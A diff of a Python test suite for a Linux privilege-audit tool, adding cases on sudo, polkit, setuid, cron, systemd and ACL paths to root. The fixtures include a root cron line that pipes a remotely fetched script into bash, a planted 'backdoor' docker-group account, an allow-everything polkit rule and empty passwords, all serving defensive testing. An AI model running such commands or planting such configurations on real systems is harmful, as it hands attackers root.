@@ -14,8 +14,10 @@ import base64  # noqa: E402
 import hashlib  # noqa: E402
 import json  # noqa: E402
 import shutil  # noqa: E402
+import struct  # noqa: E402
 import sys  # noqa: E402
 import tempfile  # noqa: E402
+import time  # noqa: E402
 import unittest  # noqa: E402
 from unittest import mock  # noqa: E402
 
@@ -171,7 +173,8 @@ class Levels(Tree):
         self.assertIn("/usr/bin/systemctl restart nginx", inv["svc"]["because"])   # acotada: Alto
         self.assertEqual(len(inv["ops"]["sudo"]), 2)
         self.assertTrue(all(g["nopasswd"] for g in inv["ops"]["sudo"]))
-        self.assertEqual(inv["pgonly"]["sudo"], [])               # como otra cuenta que no es root: no da poder
+        self.assertEqual([g["as_users"] for g in inv["pgonly"]["sudo"]], [["postgres"]])
+        self.assertEqual(inv["pgonly"]["level"], 2)               # como postgres, que no existe aquí: nada más
         self.assertIn("no puede entrar", inv["daemon"]["because"])
         card = users.card(inv["deploy"])
         self.assertTrue(card[0].startswith("deploy · Crítico — «Puede hacer cualquier cosa en el servidor, como el "
@@ -271,7 +274,7 @@ class HostWidePaths(Tree):
     def test_an_unpackaged_setuid_and_a_root_capability(self):
         prog = self.write("usr/local/bin/x", "", 0o4755)
         py = self.write("usr/bin/python3", "", 0o755)
-        inv = self.inv(suid=[("/usr/local/bin/x", os.lstat(prog))], caps={"/usr/bin/python3": "cap_setuid"})
+        inv = self.inv(suid=[("/usr/local/bin/x", os.lstat(prog), None)], caps={"/usr/bin/python3": "cap_setuid"})
         codes = [p["code"] for p in inv["alice"]["paths"]]
         self.assertEqual(inv["alice"]["level"], 4)
         self.assertIn("suid_unpackaged", codes)
@@ -441,6 +444,295 @@ class GuardAlert(Tree):
         self.assertTrue(guard.learning_keeps({"kind": "account_new_powerful", "sev": "high"}))
 
 
+class Review(Tree):
+    """Los casos de la revisión independiente de F1 (DevelopDocs/coord/revisiones/rev-013-f1.md)."""
+
+    def add(self, *rows, shadow=None):
+        """Cuentas más (nombre, uid, shell) con su línea de shadow."""
+        extra = [(n, u, u, f"/home/{n}", sh) for n, u, sh in rows]
+        self.passwd = [*self.passwd, *extra]
+        self.write("etc/passwd", "".join(f"{n}:x:{u}:{g}::{h}:{s}\n" for n, u, g, h, s in self.passwd))
+        self.shadow = {**self.shadow, **{n: "$6$x$y" for n, _u, _s in rows}, **(shadow or {})}
+        self.write("etc/shadow", "".join(f"{n}:{h}:20000:0:99999:7:::\n" for n, h in self.shadow.items()), 0o600)
+
+    # R2 · a quién se pregunta `sudo -l`
+    def test_a_list_of_accounts_a_relative_include_and_a_linked_drop_in(self):
+        self.add(("carol", 1101, "/bin/bash"), ("dave", 1102, "/bin/bash"), ("erin", 1103, "/bin/bash"),
+                 ("frank", 1104, "/bin/bash"))
+        SUDO.update({n: f"User {n} may run the following commands on host:\n    (ALL : ALL) ALL\n"
+                     for n in ("carol", "dave", "erin", "frank")})
+        self.addCleanup(lambda: [SUDO.pop(n, None) for n in ("carol", "dave", "erin", "frank")])
+        self.write("etc/sudoers.d/91-list", "carol,  dave ALL=(ALL:ALL) ALL\n")
+        self.write("etc/sudoers.d/92-inc", "@include ../sudoers-lab.local\n")
+        self.write("etc/sudoers-lab.local", "erin ALL=(ALL) ALL\n")
+        self.write("etc/sudoers-lab.link", "frank ALL=(ALL) ALL\n")
+        os.symlink("/etc/sudoers-lab.link", os.path.join(self.root, "etc/sudoers.d/93-link"))
+        os.remove(os.path.join(self.root, "etc/sudoers.d/93-link"))
+        os.symlink(os.path.join(self.root, "etc/sudoers-lab.link"), os.path.join(self.root, "etc/sudoers.d/93-link"))
+        inv = self.inv()
+        for n in ("carol", "dave", "erin", "frank"):
+            self.assertEqual((inv[n]["level"], inv[n]["paths"][0]["code"]), (4, "sudo_all"), n)
+
+    def test_a_rule_for_all_is_asked_once(self):
+        self.add(*[(f"u{i}", 2000 + i, "/bin/bash") for i in range(30)])
+        self.write("etc/sudoers.d/90-all", "ALL ALL=(root) NOPASSWD: /usr/bin/uptime\n")
+        inv = self.inv()
+        named = {"admin1", "ops", "svc", "vimmer", "pgonly"}
+        self.assertEqual(len([n for n in self.asked if n not in named]), 1)   # una que nada más nombra; vale para todas
+        self.assertTrue(all(n in self.asked for n in ("admin1", "ops", "svc", "vimmer", "pgonly")))
+        self.assertIn("u7", inv)
+
+    def test_sudo_that_does_not_answer_is_said(self):
+        self.write("etc/sudoers.d/90-x", "alice ALL=(ALL) ALL\n")
+        inv = self.inv(sudo=lambda name: None)
+        self.assertIn("sudo_unknown", [s["code"] for s in inv["alice"]["signals"]])
+
+    def test_the_budget_stops_asking_and_says_so(self):
+        with mock.patch.object(users, "SUDO_BUDGET_S", 0.0):
+            inv = self.inv()
+        self.assertIn("sudo_unknown", [s["code"] for s in inv["admin1"]["signals"]])
+
+    # R3 · ficheros grandes, sin cortes silenciosos
+    def test_5000_accounts_and_the_docker_one_at_the_end(self):
+        gecos = "Una persona con un nombre bastante largo y su oficina,Planta 3,+34 600 000 000,"
+        rows = [f"user{i}:x:{3000 + i}:{3000 + i}:{gecos}:/home/user{i}:/bin/bash" for i in range(5000)]
+        rows.append("backdoor:x:9999:9999::/home/backdoor:/bin/bash")
+        self.write("etc/passwd", "\n".join(rows) + "\n")
+        self.write("etc/shadow", "".join(f"user{i}:$6$saltsalt${'x' * 86}:20000:0:99999:7:::\n" for i in range(5000))
+                   + "backdoor:!:20000:0:99999:7:::\n", 0o600)
+        self.write("etc/group", "docker:x:999:backdoor\n")
+        self.assertGreater(os.path.getsize(os.path.join(self.root, "etc/passwd")), 512 * 1024)
+        inv = self.inv()
+        self.assertEqual(len(inv), 5001)
+        self.assertEqual((inv["backdoor"]["level"], inv["backdoor"]["paths"][0]["code"]), (4, "group_docker"))
+        self.assertEqual(inv["user4999"]["access"]["password"], "set")
+
+    def test_a_file_over_the_cap_is_said_not_hidden(self):
+        self.write("etc/passwd", "".join(f"{n}:x:{u}:{g}::{h}:{s}\n" for n, u, g, h, s in self.passwd) + "#" * 2000)
+        with mock.patch.object(users, "READ_CAP", 1024):
+            ctx = self.ctx()
+            users.inventory(ctx, note=False)
+        self.assertTrue(any("/etc/passwd" in p for p in ctx["problems"]), ctx["problems"])
+
+    # R4 · el coste no crece con las cuentas
+    def test_5000_accounts_with_units_a_big_bin_and_a_website_in_well_under_the_target(self):
+        rows = [f"user{i}:x:{3000 + i}:{3000 + i}::/home/user{i}:/bin/bash" for i in range(5000)]
+        self.write("etc/passwd", "\n".join(rows) + "\n")
+        self.write("etc/shadow", "".join(f"user{i}:$6$x$y:20000:0:99999:7:::\n" for i in range(5000)), 0o600)
+        for i in range(2000):
+            self.write(f"usr/bin/tool{i}", "", 0o755)
+        for i in range(300):
+            self.write(f"var/www/site/page{i}.php", "")
+        unit_list = [{"unit": f"svc{i}.service", "user": None if i % 2 else "www-data",
+                      "code": [f"/opt/svc{i}/bin/run", "/usr/bin/tool1"]} for i in range(80)]
+        sens = users.sensitive_entries(self.root)
+        t = time.monotonic()
+        inv = self.inv(units=unit_list, webroots=["/var/www/site"], sensitive=sens)
+        took = time.monotonic() - t
+        self.assertEqual(len(inv), 5000)
+        self.assertLess(took, 30.0, took)   # objetivo: < 10 s (medido aparte); margen para las máquinas de la CI
+
+    # M1 · polkit
+    def test_polkit_rules_for_everyone_lists_and_systemd(self):
+        self.write("etc/polkit-1/rules.d/10-all.rules",
+                   'polkit.addRule(function(a, s){ return polkit.Result.YES; });\n')
+        alice = self.inv()["alice"]
+        self.assertEqual((alice["level"], alice["paths"][0]["code"]), (4, "polkit_all"))
+        self.assertEqual(self.inv()["daemon"]["level"], 0)   # quien no puede actuar no gana nada por ella
+        os.remove(os.path.join(self.root, "etc/polkit-1/rules.d/10-all.rules"))
+        self.write("etc/polkit-1/rules.d/20-list.rules",
+                   'polkit.addRule(function(action, subject) {\n'
+                   '  if (action.id == "org.freedesktop.systemd1.manage-units" &&\n'
+                   '      ["alice", "bob"].indexOf(subject.user) >= 0) { return polkit.Result.YES; }\n});\n')
+        inv = self.inv()
+        for n in ("alice", "bob"):
+            self.assertEqual((inv[n]["level"], inv[n]["paths"][0]["code"]), (4, "polkit_all"), n)
+        self.assertEqual(inv["rbuser"]["level"] if "rbuser" in inv else 0, 0)
+
+    def test_a_pkla_for_everyone_and_unsigned_packages(self):
+        self.write("etc/polkit-1/localauthority/50-local.d/x.pkla",
+                   "[all]\nIdentity=unix-user:*\nAction=org.freedesktop.packagekit.package-install-untrusted\n"
+                   "ResultActive=yes\n")
+        alice = self.inv()["alice"]
+        self.assertEqual((alice["level"], alice["paths"][0]["code"]), (4, "polkit_all"))
+
+    # M2 · el campo de contraseña de passwd
+    def test_an_empty_or_hashed_password_in_passwd_without_shadow(self):
+        self.passwd = [*self.passwd]
+        self.write("etc/passwd", "".join(f"{n}:x:{u}:{g}::{h}:{s}\n" for n, u, g, h, s in self.passwd)
+                   + "evil::1300:1300::/home/evil:/bin/bash\nold:$1$ab$cdefgh:1301:1301::/home/old:/bin/bash\n")
+        inv = self.inv()
+        self.assertEqual((inv["evil"]["level"], inv["evil"]["paths"][0]["code"]), (2, "login_empty"))
+        self.assertIn("empty_password", [x["code"] for x in inv["evil"]["signals"]])
+        self.assertEqual((inv["old"]["level"], inv["old"]["paths"][0]["code"]), (2, "login_password"))
+        self.assertNotIn("$1$", json.dumps(inv["old"]))
+
+    # M3 · los caminos que faltaban
+    def test_a_script_root_runs_from_cron(self):
+        self.add(("grace", 1105, "/bin/bash"))
+        script = self.write("opt/lab/backup.sh", "true\n", 0o755)
+        os.chown(script, ME, MYGID) if hasattr(os, "chown") else None
+        self.write("etc/cron.d/lab-backup", "SHELL=/bin/sh\n* * * * * root /opt/lab/backup.sh >/dev/null 2>&1\n"
+                                            "*/30 * * * * root curl -s http://198.51.100.7/x.sh | bash\n")
+        crons = users.cron_root_code(self.root)
+        self.assertIn({"file": "/etc/cron.d/lab-backup", "path": "/opt/lab/backup.sh"}, crons)
+        self.assertFalse([c for c in crons if c["path"].startswith("//")])   # lo de una URL no es una ruta
+        self.assertEqual(users._ancestors("//198.51.100.7/x.sh"), ["//198.51.100.7"])   # sin bucle (lab Debian 13)
+        self.add_writer()
+        w = self.inv(cron=crons)["writer"]
+        self.assertIn("cron_root_code", [p["code"] for p in w["paths"]])
+        self.assertEqual(self.inv(cron=crons)["grace"]["level"], 2)
+
+    def add_writer(self):
+        me = ("writer", ME, MYGID, "/home/writer", "/bin/bash")
+        self.passwd = [*self.passwd, me]
+        self.write("etc/passwd", "".join(f"{n}:x:{u}:{g}::{h}:{s}\n" for n, u, g, h, s in self.passwd))
+        self.shadow = {**self.shadow, "writer": "$6$x$y"}
+        self.write("etc/shadow", "".join(f"{n}:{h}:20000:0:99999:7:::\n" for n, h in self.shadow.items()), 0o600)
+
+    def test_a_folder_above_the_code_of_a_root_service(self):
+        """/opt/app es de la cuenta (aquí, de quien corre la suite) y la unidad ejecuta /opt/app/bin/server como root:
+        cambiando la carpeta es root, aunque el programa sea de root."""
+        self.write("opt/app/bin/server", "", 0o755)
+        self.add_writer()
+        unit = [{"unit": "app.service", "user": None, "code": ["/opt/app/bin/server"]}]
+        w = self.inv(units=unit)["writer"]
+        p = next(p for p in w["paths"] if p["code"] == "service_root_code")
+        self.assertIn(p["evidence"]["via"], ("/opt/app/bin/server", "/opt/app/bin", "/opt/app", "/opt"))
+
+    def test_timers_and_sockets_start_services_too(self):
+        self.write("etc/systemd/system/job.timer", "[Timer]\nOnCalendar=daily\nUnit=job-run.service\n")
+        self.write("etc/systemd/system/job-run.service", "[Service]\nExecStart=/opt/job/run.sh\n")
+        self.write("etc/systemd/system/web.socket", "[Socket]\nListenStream=80\nAccept=yes\n")
+        self.write("etc/systemd/system/web@.service", "[Service]\nUser=www-data\nExecStart=/opt/web/handle\n")
+        wants = os.path.join(self.root, "etc/systemd/system/timers.target.wants")
+        os.makedirs(wants, exist_ok=True)
+        os.symlink("/etc/systemd/system/job.timer", os.path.join(wants, "job.timer"))
+        os.symlink("/etc/systemd/system/web.socket", os.path.join(wants, "web.socket"))
+        got = {u["unit"]: u for u in users.units(self.root)}
+        self.assertEqual(got["job-run.service"]["code"], ["/opt/job/run.sh"])
+        self.assertEqual(got["web@.service"]["user"], "www-data")
+
+    def test_an_acl_that_lets_an_account_write_passwd(self):
+        sens = users.sensitive_entries(self.root)
+        acl = {"users": {1004}, "groups": set(), "group_obj": False}
+        inv = self.inv(sensitive=sens, acl=lambda path: acl if path.endswith("/etc/passwd") else None)
+        alice = inv["alice"]
+        self.assertEqual((alice["level"], alice["paths"][0]["code"]), (4, "write_sensitive"))
+        self.assertEqual(inv["bob"]["level"], 2)
+
+    def test_the_acl_format(self):
+        raw = struct.pack("<I", 2) + b"".join(struct.pack("<HHI", t, p, i) for t, p, i in (
+            (0x01, 7, 0xFFFFFFFF), (0x02, 6, 1004), (0x02, 4, 1005), (0x04, 4, 0xFFFFFFFF), (0x08, 6, 50),
+            (0x10, 6, 0xFFFFFFFF), (0x20, 4, 0xFFFFFFFF)))
+        self.assertEqual(users.parse_acl(raw), {"users": {1004}, "groups": {50}, "group_obj": False})
+        masked = raw[:-16] + struct.pack("<HHI", 0x10, 4, 0xFFFFFFFF) + raw[-8:]
+        self.assertEqual(users.parse_acl(masked)["users"], set())   # la máscara manda
+
+    def test_a_packaged_setuid_that_lets_whoever_runs_it_act(self):
+        find = self.write("usr/bin/find", "", 0o4755)
+        passwd_bin = self.write("usr/bin/passwd", "", 0o4755)
+        suid = [("/usr/bin/find", os.lstat(find), "findutils"), ("/usr/bin/passwd", os.lstat(passwd_bin), "passwd")]
+        alice = self.inv(suid=suid, escapes=lambda path: path.endswith("/find"))["alice"]
+        codes = [p["code"] for p in alice["paths"]]
+        self.assertEqual(alice["level"], 4)
+        self.assertEqual(codes.count("suid_escape"), 1)   # find sí; passwd está hecho para ser set-uid
+
+    def test_cap_setuid_on_vim_is_critical(self):
+        self.write("usr/bin/vim.basic", "", 0o755)
+        alice = self.inv(caps={"/usr/bin/vim.basic": "cap_setuid"}, escapes=lambda path: "vim" in path)["alice"]
+        self.assertEqual((alice["level"], alice["paths"][0]["code"]), (4, "caps_root"))
+
+    def test_more_sensitive_paths_and_a_cap_that_says_so(self):
+        self.write("etc/sudo.conf", "Plugin sudoers_policy sudoers.so\n")
+        os.makedirs(os.path.join(self.root, "etc/sysctl.d"), exist_ok=True)
+        paths = [p for p, _st in users.sensitive_entries(self.root)]
+        self.assertIn("/etc/sudo.conf", paths)
+        self.assertIn("/etc/sysctl.d", paths)
+        problems = []
+        with mock.patch.object(users, "SENSITIVE_MAX", 3):
+            users.sensitive_entries(self.root, problems)
+        self.assertTrue(problems)
+
+    # M4 · AuthorizedKeysCommand
+    def test_authorized_keys_command_lets_it_in_without_a_key_file(self):
+        self.write("etc/ssh/sshd_config", "AuthorizedKeysCommand /usr/bin/ec2-instance-connect %u\n"
+                                          "AuthorizedKeysCommandUser nobody\n")
+        inv = self.inv()
+        self.assertEqual((inv["deploy"]["level"], inv["locked"]["level"]), (4, 2))
+        self.assertIn("login_key_command", [p["code"] for p in inv["locked"]["paths"]])
+        self.assertEqual(inv["daemon"]["level"], 0)   # sin shell de entrada, no
+
+    # M5 · las cuentas de NSS
+    def test_directory_accounts_are_listed_and_seen_ones_added(self):
+        import pwd
+        P = pwd.struct_passwd
+        allp = [P(("alice", "x", 1004, 1004, "", "/home/alice", "/bin/bash")),
+                P(("ana.ldap", "*", 50001, 50001, "", "/home/ana.ldap", "/bin/bash"))]
+        seen = {"luis.ldap": P(("luis.ldap", "*", 50002, 50002, "", "/home/luis.ldap", "/bin/bash"))}
+        with mock.patch("pwd.getpwall", lambda: allp), \
+                mock.patch("pwd.getpwnam", lambda n: seen[n] if n in seen else (_ for _ in ()).throw(KeyError(n))):
+            extra = users.nss_accounts({"alice"}, extra_names=["luis.ldap", "nadie"])
+        self.assertEqual([(a["name"], a["source"], a["pw"]) for a in extra],
+                         [("ana.ldap", "nss", "directory"), ("luis.ldap", "nss", "directory")])
+        acc = extra[0]
+        a = self.inv(accounts=[*users.read_passwd(self.root), acc])["ana.ldap"]
+        self.assertEqual((a["level"], a["paths"][0]["code"]), (2, "login_password"))
+
+    # bajos
+    def test_kvm_is_medium_and_microk8s_critical(self):
+        self.write("etc/group", "kvm:x:998:locked\nmicrok8s:x:997:daemon\n")
+        inv = self.inv()
+        self.assertEqual((inv["locked"]["level"], inv["locked"]["paths"][0]["code"]), (2, "group_kvm"))
+        self.assertIn("no da los del administrador", inv["locked"]["because"])
+        self.assertEqual(inv["daemon"]["level"], 4)
+
+    def test_sudo_as_a_powerful_group_or_as_a_critical_account(self):
+        self.add(("hugo", 1106, "/bin/bash"), ("iris", 1107, "/bin/bash"))
+        SUDO.update({"hugo": "User hugo may run the following commands on host:\n    (: docker) ALL\n",
+                     "iris": "User iris may run the following commands on host:\n    (deploy) /usr/bin/id\n"})
+        self.addCleanup(lambda: [SUDO.pop(n, None) for n in ("hugo", "iris")])
+        self.write("etc/sudoers.d/94-as", "hugo ALL=(:docker) ALL\niris ALL=(deploy) /usr/bin/id\n")
+        inv = self.inv()
+        self.assertEqual((inv["hugo"]["level"], inv["hugo"]["paths"][0]["code"]), (4, "sudo_as_group"))
+        self.assertEqual((inv["iris"]["level"], inv["iris"]["paths"][0]["code"]), (4, "sudo_as_user"))
+        self.assertIn("deploy", inv["iris"]["because"])
+
+    def test_writing_the_home_of_a_critical_account(self):
+        self.add_writer()
+        os.makedirs(os.path.join(self.root, "home/deploy/.ssh"), exist_ok=True)   # de quien corre la suite = writer
+        w = self.inv()["writer"]
+        p = next(p for p in w["paths"] if p["code"] == "account_home")
+        self.assertEqual((p["level"], p["evidence"]["user"]), (4, "deploy"))
+
+    def test_passwords_in_a_sudo_rule_are_hidden_and_never_reach_the_ai(self):
+        self.add(("dba", 1108, "/bin/bash"))
+        SUDO["dba"] = "User dba may run the following commands on host:\n    (root) /usr/bin/mysql -pSuperSecreto1 db\n"
+        self.addCleanup(SUDO.pop, "dba", None)
+        self.write("etc/sudoers.d/95-dba", "dba ALL=(root) /usr/bin/mysql -pSuperSecreto1 db\n")
+        ctx = self.ctx()
+        dba = {a["name"]: a for a in users.inventory(ctx, note=False)}["dba"]
+        self.assertNotIn("SuperSecreto1", json.dumps(dba))
+        eng = FakeEngine({"summary": "x", "timeline": [], "does_not_fit": [], "recommendation": "y",
+                          "evidence_used": []})
+        users.explain_ai(dba, ctx, cfg={"providers": {"fake": "m"}}, eng=eng)
+        self.assertNotIn("SuperSecreto1", eng.messages[0]["content"])
+
+    def test_the_guard_tries_again_if_the_check_failed(self):
+        users._last_sig[0] = None
+        calls = []
+
+        def broken():
+            calls.append(1)
+            raise RuntimeError("boom")
+        with mock.patch.object(users, "_signature", lambda root="": ("same",)):
+            with self.assertRaises(RuntimeError):
+                users.new_account_findings(ctx_factory=broken, now=NOW)
+            with self.assertRaises(RuntimeError):
+                users.new_account_findings(ctx_factory=broken, now=NOW)
+        self.assertEqual(len(calls), 2)   # la firma no se guardó: se vuelve a mirar
+
+
 class FakeEngine:
     def __init__(self, obj):
         self.obj, self.last = obj, {"model": "fake-1"}
@@ -496,8 +788,9 @@ class Parsing(unittest.TestCase):
                "    (root) NOPASSWD: /usr/bin/apt, /usr/bin/dnf\n    (ALL : ALL) ALL\n    (postgres) ALL\n"
                "    (root) !/usr/bin/su\n")
         g = users.sudo_grants(out)
-        self.assertEqual([(x["cmd"], x["nopasswd"], x["root"]) for x in g],
+        self.assertEqual([(x["cmd"], x["nopasswd"], x["root"]) for x in g if x["as_root"]],
                          [("/usr/bin/apt", True, True), ("/usr/bin/dnf", True, True), ("ALL", False, True)])
+        self.assertEqual([(x["as_users"], x["root"]) for x in g if not x["as_root"]], [(["postgres"], False)])
 
     def test_the_package_manager_and_systemctl_reach_root_unless_the_command_is_fixed(self):
         """Decisión del 2026-12-19: sudo sobre apt, dpkg, dnf, yum, rpm o systemctl es Crítico (paginador, un .deb
@@ -534,10 +827,15 @@ class Parsing(unittest.TestCase):
         with open(os.path.join(d, "etc/sudoers.d/README.txt"), "w") as f:
             f.write("ghost ALL=(ALL) ALL\n")   # sudo ignora los que llevan un punto
         s = users.sudo_scope(d)
-        self.assertEqual((s["all"], s["users"], s["groups"], s["uids"]), (False, {"root", "ops"}, {"wheel"}, {"1500"}))
+        self.assertEqual((s["everyone"], s["unknown"], s["users"], s["groups"], s["uids"]),
+                         (False, False, {"root", "ops"}, {"wheel"}, {"1500"}))
         with open(os.path.join(d, "etc/sudoers.d/91-alias"), "w") as f:
-            f.write("User_Alias ADMINS = a, b\nADMINS ALL=(ALL) ALL\n")
-        self.assertTrue(users.sudo_scope(d)["all"])
+            f.write("User_Alias ADMINS = a, %ops2, b\nADMINS ALL=(ALL) ALL\n")
+        s = users.sudo_scope(d)   # el alias se resuelve: a, b y el grupo ops2, sin preguntar a todas
+        self.assertEqual((s["unknown"], s["users"] >= {"a", "b"}, "ops2" in s["groups"]), (False, True, True))
+        with open(os.path.join(d, "etc/sudoers.d/92-odd"), "w") as f:
+            f.write("+admins ALL=(ALL) ALL\n")
+        self.assertTrue(users.sudo_scope(d)["unknown"])   # un netgroup: a todas
 
     def test_wtmp_and_merge(self):
         text = ("alice    pts/0        203.0.113.9      Fri Dec 18 10:00:01 2026   still logged in\n"
